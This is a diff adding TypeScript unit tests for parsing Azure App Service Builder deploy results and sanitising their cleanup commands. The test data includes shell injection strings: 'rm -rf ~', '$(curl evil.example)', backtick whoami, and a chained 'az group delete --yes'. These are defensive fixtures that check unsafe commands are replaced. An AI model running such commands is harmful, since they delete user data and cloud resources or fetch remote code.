@@ -29,6 +29,65 @@ suite('parseDeployResultJson', () => {
         }
     });
 
+    suite('App Service Builder artifact', () => {
+        const builderAppId = '/subscriptions/0000/resourceGroups/rg-builder/providers/Microsoft.Web/builderApps/todo-app';
+        const builderResult = (extra: Record<string, unknown> = {}) => JSON.stringify({
+            status: 'succeeded',
+            resourceGroupName: 'rg-builder',
+            region: 'westus2',
+            endpoints: { web: 'https://todo-app.westus2.builder.azure.example' },
+            createdResources: [{ id: builderAppId, name: 'todo-app', type: 'Microsoft.Web/builderApps', classification: 'expected', provisioningState: 'Succeeded' }],
+            cleanupCommand: 'builder app delete --name todo-app',
+            ...extra,
+        });
+
+        test('renders the endpoint, Builder resource, and Builder cleanup command', () => {
+            const result = parseDeployResultJson(builderResult());
+
+            assert.strictEqual(result.deploymentTarget, 'appServiceBuilder');
+            assert.strictEqual(result.primaryEndpoint?.url, 'https://todo-app.westus2.builder.azure.example');
+            assert.deepStrictEqual(result.resources.map(r => [r.type, r.name]), [['App Service Builder app', 'todo-app']]);
+            assert.strictEqual(result.cleanupCommand, 'builder app delete --name todo-app');
+            assert.strictEqual(getDeployResultRenderIssue(builderResult(), result), undefined);
+        });
+
+        test('never offers resource-group deletion for a Builder deployment', () => {
+            const result = parseDeployResultJson(builderResult({ cleanupCommand: undefined }));
+
+            assert.strictEqual(result.cleanupCommand, 'builder app delete --name "todo-app"');
+        });
+
+        for (const cleanupCommand of [
+            'builder app delete --name todo-app; az group delete -n rg-builder --yes',
+            'builder app delete --name $(curl evil.example)',
+            'builder app delete --name todo-app && rm -rf ~',
+            'builder app delete --name `whoami`',
+            'az group delete -n rg-builder --yes',
+            'builder app delete --name todo-app\nrm -rf ~',
+        ]) {
+            test(`replaces an unsafe artifact cleanup command ${JSON.stringify(cleanupCommand)}`, () => {
+                const result = parseDeployResultJson(builderResult({ cleanupCommand }));
+
+                assert.strictEqual(result.cleanupCommand, 'builder app delete --name "todo-app"');
+            });
+        }
+
+        test('quotes a hostile Builder app name in the derived cleanup command', () => {
+            const result = parseDeployResultJson(builderResult({
+                cleanupCommand: undefined,
+                createdResources: [{ name: 'x"; rm -rf ~; echo "$HOME', type: 'Microsoft.Web/builderApps' }],
+            }));
+
+            assert.strictEqual(result.cleanupCommand, 'builder app delete --name "x\\"; rm -rf ~; echo \\"\\$HOME"');
+        });
+
+        test('detects the Builder path from an explicit deploymentTarget or a resource ID', () => {
+            assert.strictEqual(parseDeployResultJson(JSON.stringify({ deploymentTarget: 'appServiceBuilder' })).deploymentTarget, 'appServiceBuilder');
+            assert.strictEqual(parseDeployResultJson(JSON.stringify({ resourceIds: [builderAppId] })).deploymentTarget, 'appServiceBuilder');
+            assert.strictEqual(parseDeployResultJson(JSON.stringify({ resourceGroupName: 'rg' })).deploymentTarget, 'azure');
+        });
+    });
+
     suite('object-map artifact (scrapbook fixture)', () => {
         const content = () => readDeployResult(scrapbookProjectFolder);
 
